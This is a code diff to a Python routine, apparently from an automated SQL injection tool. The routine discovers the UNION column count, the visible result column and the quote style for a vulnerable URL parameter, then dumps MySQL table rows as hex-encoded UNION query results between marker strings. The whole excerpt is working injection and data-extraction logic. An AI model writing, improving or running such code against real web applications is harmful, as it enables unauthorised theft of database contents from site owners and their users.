@@ -1576,22 +1576,25 @@ def dump_mysql_table_data(
                 "failure_reason": failure_reason[:240],
             })
 
+    quote_style = _mysql_default_quote_style(context)
     if union_columns is not None:
-        _verify_mysql_union_columns(url, parameter, selected, context, union_columns, request, report)
-    if union_columns is None:
-        marker = _MARKER
-        for count in range(1, MAX_UNION_COLUMNS + 1):
-            probe = _mysql_metadata_union_value(selected, context, f"'{marker}'", count)
-            first = request(_make_url(url, parameter, probe))
-            report(probe, count * 2 - 1, first)
-            second = request(_make_url(url, parameter, probe))
-            report(probe, count * 2, second)
-            if (_union_marker_is_query_result(first, probe) and _union_marker_is_query_result(second, probe)
-                    and first.status_code == second.status_code):
-                union_columns = count
-                break
+        visible_columns = _verify_mysql_union_columns(
+            url, parameter, selected, context, union_columns, request, report
+        )
+    else:
+        shape = _discover_mysql_union_shape(
+            selected, context,
+            lambda value: request(_make_url(url, parameter, value)),
+            report,
+        )
+        if shape is None:
+            raise ValueError("No repeatable UNION query result was verified.")
+        union_columns, visible_columns, quote_style = shape
     if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
         raise ValueError("No repeatable UNION query result was verified.")
+    if not visible_columns:
+        raise ValueError("No rendered UNION result column was verified.")
+    result_column = visible_columns[0]
 
     def ident(name: str) -> str:
         return chr(96) + name.replace(chr(96), chr(96) * 2) + chr(96)
@@ -1607,7 +1610,10 @@ def dump_mysql_table_data(
             f"HEX(CONCAT_WS(0x1f,{selected_expr})) FROM {table_ref} "
             f"LIMIT {offset},1),'NO_ROW'),':SWARM_DUMP_END')"
         )
-        value = _mysql_metadata_union_value(selected, context, expression, union_columns)
+        value = _mysql_metadata_union_value(
+            selected, context, expression, union_columns,
+            quote_style=quote_style, expression_index=result_column,
+        )
         repeated_rows = []
         for repetition in (1, 2):
             observation = request(_make_url(url, parameter, value))
